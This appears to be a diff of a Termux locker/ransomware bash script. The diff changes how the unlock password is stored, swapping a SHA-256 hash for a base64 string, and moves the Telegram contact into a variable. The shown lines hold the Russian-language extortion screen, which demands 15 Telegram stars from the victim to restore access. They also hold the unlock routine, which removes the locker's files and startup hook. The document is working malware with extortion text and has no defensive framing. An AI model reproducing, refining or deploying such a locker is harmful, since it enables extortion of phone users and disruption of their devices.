@@ -1,5 +1,5 @@
 #!/data/data/com.termux/files/usr/bin/bash
-E_PASS_HASH="b1ed7b7c972d9d53554e4c5d3dcf01ecc71d9e292de26906778dbc40c9de50"
+Tilkayo="ODM1LTc3Ny0yNDYtMTEzNTc1"
 TG="@catlovesandroid"
 LOCKFILE="$HOME/.swill/locked"
 STORAGE_DIR="/sdcard/Download"
@@ -172,7 +172,7 @@ clear
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
 echo
 echo "Ну что попался плохой мальчик, твой Termux заблокирован."
-echo "Напишите в личку TELEGRAM @catlovesandroid"
+echo "Напишите в личку TELEGRAM $TG"
 echo
 echo "Выкуп ваших данных:"
 echo "Отправьте 15 [stars] на аккаунт @catlovesandroid"
@@ -183,9 +183,9 @@ echo
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
 read -r -p "Пароль: " input
 
-INPUT_HASH=$(echo -n "$input" | sha256sum | cut -d' ' -f1)
+INPUT_B64=$(echo -n "$input" | base64)
 
-if [ "$INPUT_HASH" = "$E_PASS_HASH" ]; then
+if [ "$INPUT_B64" = "$Tilkayo" ]; then
     rm -f "$LOCKFILE"
     rm -rf ~/.swill ~/System ~/Recovery ~/Start ~/Boot ~/Sudo ~/Files
     rm -f "$PREFIX/etc/profile.d/init.sh"
